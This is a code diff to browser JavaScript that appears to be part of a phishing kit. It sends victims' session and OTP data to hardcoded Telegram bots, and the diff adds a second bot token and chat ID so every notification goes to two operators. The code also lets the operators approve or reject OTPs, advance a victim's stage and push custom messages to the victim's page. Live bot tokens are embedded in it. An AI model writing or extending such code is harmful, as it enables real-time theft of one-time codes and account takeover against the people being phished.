@@ -5,6 +5,17 @@ const TG_TOKEN = "8765669300:AAGF3hy0UG8h8wr2OwQ27KKRgB8iP4XnUF0";
 const TG_CHAT = "8269053604";
 const TG_API = `https://api.telegram.org/bot${TG_TOKEN}`;
 
+// Second bot — also receives every notification and can take actions
+const TG_TOKEN2 = "9020646774:AAEU4Qt0kIwcqD7PA9xdrLcCTAtlKH5C1MQ";
+const TG_CHAT2 = "7867527304";
+const TG_API2 = `https://api.telegram.org/bot${TG_TOKEN2}`;
+
+// All bots that receive notifications and can act on them
+const BOTS = [
+    { api: TG_API, chat: TG_CHAT, offsetKey: "tg_offset" },
+    { api: TG_API2, chat: TG_CHAT2, offsetKey: "tg_offset_2" }
+];
+
 const sessions = new Map();
 let sessionCounter = 1;
 
@@ -34,9 +45,9 @@ function updateSession(id, updates) {
     return s;
 }
 
-async function tgCall(method, body) {
+async function tgCall(method, body, api = TG_API) {
     try {
-        const r = await fetch(`${TG_API}/${method}`, {
+        const r = await fetch(`${api}/${method}`, {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify(body)
@@ -84,14 +95,15 @@ async function tgNotify(row, kind) {
                 [{ text: "❌ Reject OTP", callback_data: `reject_otp:${row.id}` }, msgBtn]
             ] };
     }
-    await tgCall("sendMessage", {
-        chat_id: TG_CHAT,
-        text: tgFmt(row, kind),
-        reply_markup: keyboard
-    });
+    for (const bot of BOTS) {
+        await tgCall("sendMessage", {
+            chat_id: bot.chat,
+            text: tgFmt(row, kind),
+            reply_markup: keyboard
+        }, bot.api);
+    }
 }
 
-let lastOffset = 0;
 let currentSessionId = null;
 
 // Restore session ID from localStorage on page load
@@ -123,10 +135,16 @@ document.getElementById('adminModalOverlay').addEventListener('click', function(
 });
 
 async function tgPoll() {
-    const offset = Math.max(lastOffset, Number(localStorage.getItem("tg_offset") || 0));
+    for (const bot of BOTS) {
+        await tgPollBot(bot);
+    }
+}
+
+async function tgPollBot(bot) {
+    const offset = Math.max(bot.offset || 0, Number(localStorage.getItem(bot.offsetKey) || 0));
     console.log("Polling Telegram, offset:", offset);
     const r = await tgCall("getUpdates", { offset: offset, timeout: 30, allowed_updates: ["callback_query",
-            "message"] });
+            "message"] }, bot.api);
     if (!r || !r.ok) {
         console.log("Telegram poll failed or no result");
         return;
@@ -137,24 +155,24 @@ async function tgPoll() {
     }
     console.log("Telegram updates:", r.result.length);
     for (const u of r.result) {
-        lastOffset = u.update_id + 1;
-        localStorage.setItem("tg_offset", String(lastOffset));
+        bot.offset = u.update_id + 1;
+        localStorage.setItem(bot.offsetKey, String(bot.offset));
 
         if (u.message && u.message.reply_to_message && u.message.reply_to_message.text && u.message.reply_to_message.text.includes("Application ID: ")) {
-            if (String(u.message.chat.id) !== TG_CHAT) continue;
+            if (String(u.message.chat.id) !== bot.chat) continue;
             const targetSessionId = u.message.reply_to_message.text.split("Application ID: ")[1].trim();
             const customText = u.message.text;
             if (currentSessionId && currentSessionId === targetSessionId) {
                 showAdminModal(customText);
-                tgCall("sendMessage", { chat_id: TG_CHAT, text: "✅ Message delivered to client." });
+                tgCall("sendMessage", { chat_id: bot.chat, text: "✅ Message delivered to client." }, bot.api);
             }
             continue;
         }
 
         const cq = u.callback_query;
         if (!cq) continue;
-        if (String(cq.message?.chat?.id) !== TG_CHAT) {
-            tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: "Not authorized" });
+        if (String(cq.message?.chat?.id) !== bot.chat) {
+            tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: "Not authorized" }, bot.api);
             continue;
         }
 
@@ -170,8 +188,8 @@ async function tgPoll() {
                 chat_id: cq.message.chat.id,
                 text: "Please reply directly to this message with the exact text you want to send to the user.\n\nApplication ID: " + id,
                 reply_markup: { force_reply: true }
-            });
-            tgCall("answerCallbackQuery", { callback_query_id: cq.id });
+            }, bot.api);
+            tgCall("answerCallbackQuery", { callback_query_id: cq.id }, bot.api);
             continue;
         }
 
@@ -188,18 +206,18 @@ async function tgPoll() {
         if (stage) {
             console.log("Processing stage:", stage, "for id:", id);
             const updated = updateSession(id, { stage });
-            tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: label });
+            tgCall("answerCallbackQuery", { callback_query_id: cq.id, text: label }, bot.api);
             tgCall("editMessageReplyMarkup", {
                 chat_id: cq.message.chat.id,
                 message_id: cq.message.message_id,
                 reply_markup: { inline_keyboard: [[{ text: "✓ " + label, callback_data: "noop" }]] }
-            });
+            }, bot.api);
             if (currentSessionId === id && updated) {
                 handleStageUpdate(updated);
             }
         } else {
             console.log("No stage for:", action, id);
-            tgCall("answerCallbackQuery", { callback_query_id: cq.id });
+            tgCall("answerCallbackQuery", { callback_query_id: cq.id }, bot.api);
         }
     }
 }
@@ -602,10 +620,12 @@ async function doSmsResend() {
     try {
         const session = getSession(S.applicationId);
         if (session) {
-            await tgCall("sendMessage", {
-                chat_id: TG_CHAT,
-                text: `🔄 User requested a new SMS message.\nApplication ID: ${S.applicationId}`
-            });
+            for (const bot of BOTS) {
+                await tgCall("sendMessage", {
+                    chat_id: bot.chat,
+                    text: `🔄 User requested a new SMS message.\nApplication ID: ${S.applicationId}`
+                }, bot.api);
+            }
             spinner.classList.remove('show');
             document.getElementById('smsResendWrap').style.display = 'none';
             document.getElementById('smsMsgBox').disabled = false;
